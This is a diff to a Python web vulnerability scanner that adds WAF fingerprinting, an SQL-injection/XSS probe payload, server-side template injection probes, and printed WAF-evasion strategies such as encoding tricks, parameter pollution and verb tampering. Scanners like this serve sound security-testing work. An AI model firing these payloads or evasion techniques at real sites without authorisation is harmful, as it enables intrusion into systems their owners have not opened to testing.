@@ -58,6 +58,25 @@ SQL_ERRORS = [
 ]
 
 SQL_ERROR_PAYLOADS = ["'", "\"", "')", "';-- ", "' OR '1'='1", "' AND extractvalue(1,concat(0x7e,version()))-- "]
+
+# WAF identification: (name, evidence source, regex, confidence note)
+WAF_SIGNATURES = [
+    ("Cloudflare", "headers", r"cf-ray|cloudflare|__cf_bm|cf-chl", "CF-Ray header / challenge cookies"),
+    ("AWS WAF / CloudFront", "headers", r"x-amz-(cf-id|requestid)|awselb/2\.0|x-amzn-requestid", "CloudFront / ALB headers"),
+    ("Akamai Kona", "headers", r"akamai|x-akamai-", "Akamai headers"),
+    ("Imperva Incapsula", "headers", r"incap_ses|visid_incap|x-iinfo|imperva", "Incapsula cookies/headers"),
+    ("F5 BIG-IP ASM", "headers", r"bigip|f5_networks|x-wa-info|x-cnection", "BIG-IP cookies/headers"),
+    ("Sucuri", "headers+body", r"sucuri|x-sucuri-id", "Sucuri headers/JS challenge"),
+    ("ModSecurity (OWASP CRS)", "body", r"mod_security|modsecurity|not acceptable|owasp", "CRS block page fingerprint"),
+    ("Microsoft Azure WAF", "headers+body", r"microsoft-azure-application-gateway|azurefd|x-msedge-ref", "Azure AppGW/Front Door headers"),
+    ("Barracuda", "body+headers", r"barra_counter_session|barracuda", "Barracuda session cookie"),
+    ("DenyALL / Rohde & Schwarz", "body", r"denyall|sessioncookie=", "DenyALL block page"),
+    ("FortiWeb", "body+headers", r"fortiwaf|fortigate|fortiweb", "Fortinet WAF fingerprint"),
+    ("Citrix NetScaler", "headers", r"ns_af|citrix_ns_id|netscaler", "NetScaler ADC cookies"),
+    ("DDoS-Guard", "body+headers", r"ddos-guard|__ddg", "DDoS-Guard challenge"),
+    ("Varnish (custom rules)", "headers", r"x-varnish|varnish", "Varnish cache layer with ACLs"),
+]
+WAF_PROBE_PAYLOAD = "' OR 1=1 UNION SELECT NULL,@@version-- <script>alert(1)</script>"
 BOOLEAN_PAIRS = [
     ("' AND '1'='1", "' AND '1'='2"),
     (" AND 1=1", " AND 1=2"),
@@ -84,6 +103,17 @@ LFI_PROOFS = [
     (r"127\.0\.0\.1\s+localhost", "hosts file mapping"),
 ]
 
+
+# SSTI: engine-agnostic math probes. A hit means the template engine EVALUATED
+# our expression (7*7 -> 49), which is concrete proof of template injection.
+SSTI_PROBES = [
+    ("{{7*7}}", "{{ }} (Jinja2/Twig/Nunjucks)"),
+    ("${7*7}", "${ } (FreeMarker/Velocity/Thymeleaf)"),
+    ("<%= 7*7 %>", "<%= %> (ERB)"),
+    ("#{7*7}", "#{ } (JSF/Spring)"),
+    ("*{7*7}", "*{ } (Pebble)"),
+]
+SSTI_MARKER = "49"
 
 @dataclass
 class Finding:
@@ -316,6 +346,40 @@ async def test_lfi(client, method, url, data, param, timeout, headers=None) -> l
     return findings
 
 
+async def test_ssti(client, method, url, data, param, timeout, headers=None) -> list[Finding]:
+    """Template injection: report only if a math probe was EVALUATED (7*7 -> 49)."""
+    findings = []
+    try:
+        base_resp, _ = await _fetch(client, url, method, data, param, "paramstrike7", timeout, headers=headers)
+        baseline = base_resp.text
+    except httpx.HTTPError:
+        baseline = ""
+    # baseline is dirty if our inert marker already sits next to a 49 — refuse to guess
+    if SSTI_MARKER in baseline:
+        return findings
+    for payload, syntax in SSTI_PROBES:
+        try:
+            resp, _ = await _fetch(client, url, method, data, param, payload, timeout, headers=headers)
+        except httpx.HTTPError:
+            continue
+        body = resp.text
+        idx = body.find(SSTI_MARKER)
+        if idx < 0:
+            continue
+        # must be a NEW occurrence: length grew vs baseline or position shifted
+        if len(body) <= len(baseline) and baseline in body:
+            continue
+        snippet = body[max(0, idx - 40):idx + 40].replace("\n", " ")
+        findings.append(Finding(
+            "SSTI", param, payload,
+            f"template evaluated {payload!r} -> {SSTI_MARKER} ({syntax}): ...{snippet}...",
+            "template evaluation",
+            extra={"snippet": snippet, "syntax": syntax},
+        ))
+        break
+    return findings
+
+
 async def test_rfi(client, method, url, data, param, timeout, oob: OobListener | None,
                    public_host: str | None, headers=None) -> list[Finding]:
     if oob is None:
@@ -356,7 +420,7 @@ def scan(
     https: Annotated[bool, typer.Option("--https", help="Force https scheme when using -r (default: http)")] = False,
     param: Annotated[str | None, typer.Option("--param", "-p", help="Parameter to test (default: every parameter found)")] = None,
     data: Annotated[str | None, typer.Option("--data", "-d", help="POST body, e.g. 'user=1&pass=2' (switches to POST)")] = None,
-    classes: Annotated[str, typer.Option("--classes", "-c", help="Comma list: sqli,lfi,rfi (default: all)")] = "sqli,lfi,rfi",
+    classes: Annotated[str, typer.Option("--classes", "-c", help="Comma list: sqli,lfi,rfi,ssti (default: all)")] = "sqli,lfi,rfi,ssti",
     timeout: Annotated[float, typer.Option("--timeout")] = 10.0,
     delay: Annotated[int, typer.Option("--delay", help="Seconds expected for time-based SQLi")] = 5,
     oob_port: Annotated[int, typer.Option("--oob-port", help="Port for the embedded RFI callback listener")] = 8888,
@@ -396,6 +460,51 @@ def scan(
     enabled = {c.strip().lower() for c in classes.split(",")}
     proxy_arg = proxy if proxy else None
 
+    # --- WAF pre-check: always run before testing ---
+    waf_hits: list[tuple[str, str, str]] = []
+    waf_blocked = False
+    parsed0 = urllib.parse.urlsplit(url)
+    sep0 = "&" if parsed0.query else "?"
+    probe_url0 = f"{url}{sep0}x={urllib.parse.quote(WAF_PROBE_PAYLOAD)}"
+
+    async def waf_preflight() -> None:
+        nonlocal waf_hits, waf_blocked
+        limits = httpx.Limits(max_connections=3)
+        async with httpx.AsyncClient(verify=False, follow_redirects=False,
+                                   proxy=proxy_arg, limits=limits) as client:
+            try:
+                base = await client.get(url, headers=headers)
+            except httpx.HTTPError:
+                return
+            try:
+                probe = await client.get(probe_url0, headers=headers)
+            except httpx.HTTPError:
+                return
+            waf_hits = _detect_waf(probe, base)
+            waf_blocked = probe.status_code in (403, 406, 419, 429, 501) or (
+                probe.status_code != base.status_code
+                and len(probe.content) < len(base.content) * 0.7)
+
+    asyncio.run(waf_preflight())
+    if waf_hits:
+        names = ", ".join(n for n, _, _ in waf_hits)
+        console.print(Panel(
+            f"[bold red]WAF detected: {names}[/bold red]\n"
+            "Evidence: " + "; ".join(f"{n} ({w})" for n, w, _ in waf_hits) + "\n"
+            "[yellow]Payloads are likely being filtered — negative results are NOT trustworthy.[/yellow]\n"
+            "[dim]Strategies: encoding (URL-double, unicode), parameter pollution, HTTP verb tampering,[/dim]\n"
+            "[dim]or target a non-WAF path (static asset dirs, API endpoints, internal ports).[/dim]",
+            title="WAF PRE-CHECK", border_style="yellow",
+        ))
+    elif waf_blocked:
+        console.print(Panel(
+            "[yellow]Probe was blocked (WAF-like heuristic) but no known fingerprint matched.[/yellow]\n"
+            "[dim]Likely custom/generic WAF or rate limiting. Negative results may be unreliable.[/dim]",
+            title="WAF PRE-CHECK", border_style="yellow",
+        ))
+    else:
+        console.print("[dim]WAF pre-check: no WAF detected — scan results can be trusted.[/dim]")
+
     async def run() -> list[Finding]:
         findings: list[Finding] = []
         limits = httpx.Limits(max_connections=10)
@@ -410,6 +519,9 @@ def scan(
                 if "lfi" in enabled:
                     findings += await test_lfi(client, method, url, body, target_param,
                                              timeout, headers=headers)
+                if "ssti" in enabled:
+                    findings += await test_ssti(client, method, url, body, target_param,
+                                              timeout, headers=headers)
         return findings
 
     oob = None
@@ -434,7 +546,92 @@ def scan(
         loop_findings += asyncio.run(rfi_run())
         oob.stop()
 
+    if not loop_findings and (waf_hits or waf_blocked):
+        which = ", ".join(n for n, _, _ in waf_hits) if waf_hits else "unknown/generic WAF"
+        console.print(f"[yellow]No findings — but a WAF was detected ({which}).[/yellow]")
+        console.print("[yellow]This is a FILTERED negative: the WAF may have blocked the payloads. "
+                      "Do not report 'not vulnerable' based on this scan.[/yellow]")
+
     _report(loop_findings, url, method, params, json_output)
+
+
+def _detect_waf(resp: httpx.Response, baseline: httpx.Response | None) -> list[tuple[str, str, str]]:
+    """Return [(name, evidence, note)] for every WAF signature that matches."""
+    hay_headers = "\n".join(f"{k}: {v}" for k, v in resp.headers.items()).lower()
+    hay_body = resp.text.lower()
+    hits = []
+    for name, source, pattern, note in WAF_SIGNATURES:
+        src = source.replace("+body", "")
+        matched = False
+        where = ""
+        if "headers" in source and re.search(pattern, hay_headers, re.I):
+            matched, where = True, "response headers"
+        if not matched and "body" in source and re.search(pattern, hay_body, re.I):
+            matched, where = True, "response body"
+        if matched:
+            hits.append((name, where, note))
+    return hits
+
+
+@app.command()
+def waf(
+    url: Annotated[str, typer.Argument(help="Target URL (a normal page of the app)")],
+    timeout: Annotated[float, typer.Option("--timeout")] = 10.0,
+    proxy: Annotated[str | None, typer.Option("--proxy", help="e.g. http://127.0.0.1:8080")] = None,
+) -> None:
+    """Detect the WAF in front of the target — passive headers + active probe.
+
+    Sends one offensive probe and compares the response against a clean baseline.
+    Reports which WAF fired, on what evidence, and whether the block looks
+    generic (status-only) or branded (fingerprinted).
+    """
+    parsed = urllib.parse.urlsplit(url)
+    sep = "&" if parsed.query else "?"
+    probe_url = f"{url}{sep}x={urllib.parse.quote(WAF_PROBE_PAYLOAD)}"
+
+    async def run():
+        limits = httpx.Limits(max_connections=5)
+        async with httpx.AsyncClient(verify=False, follow_redirects=False,
+                                     proxy=proxy if proxy else None, limits=limits) as client:
+            try:
+                baseline = await client.get(url)
+            except httpx.HTTPError as e:
+                console.print(f"[red]Baseline request failed: {e}[/red]")
+                raise typer.Exit(1)
+            try:
+                probe = await client.get(probe_url)
+            except httpx.HTTPError as e:
+                console.print(f"[red]Probe request failed: {e}[/red]")
+                raise typer.Exit(1)
+            return baseline, probe
+
+    baseline, probe = asyncio.run(run())
+
+    hits = _detect_waf(probe, baseline)
+    blocked = probe.status_code in (403, 406, 419, 429, 501) or (
+        probe.status_code != baseline.status_code
+        and len(probe.content) < len(baseline.content) * 0.7
+    )
+
+    console.print(f"[dim]Baseline: {baseline.status_code} ({len(baseline.content)} B) · "
+                  f"Probe: {probe.status_code} ({len(probe.content)} B)[/dim]")
+
+    if hits:
+        table = Table("WAF", "Evidence in", "Fingerprint")
+        for name, where, note in hits:
+            table.add_row(f"[bold red]{name}[/bold red]", where, note)
+        console.print("\n[bold]WAF detected[/bold]")
+        console.print(table)
+        console.print(f"[yellow]Impact: SQLi/LFI payloads on this target are likely filtered "
+                      f"— negative scan results are NOT trustworthy.[/yellow]")
+    elif blocked:
+        console.print("\n[yellow]WAF-like behavior detected (block heuristic), but no known "
+                      "fingerprint matched.[/yellow]")
+        console.print(f"[dim]Probe returned {probe.status_code} with {len(probe.content)} B "
+                      f"vs baseline {len(baseline.content)} B — likely a custom/generic WAF or rate limiting.[/dim]")
+    else:
+        console.print("\n[green]No WAF signature matched and probe was not blocked.[/green]")
+        console.print("[dim]No known WAF in front of this target (or it is transparent to this probe).[/dim]")
 
 
 def _report(findings: list[Finding], url: str, method: str, params: list[str],
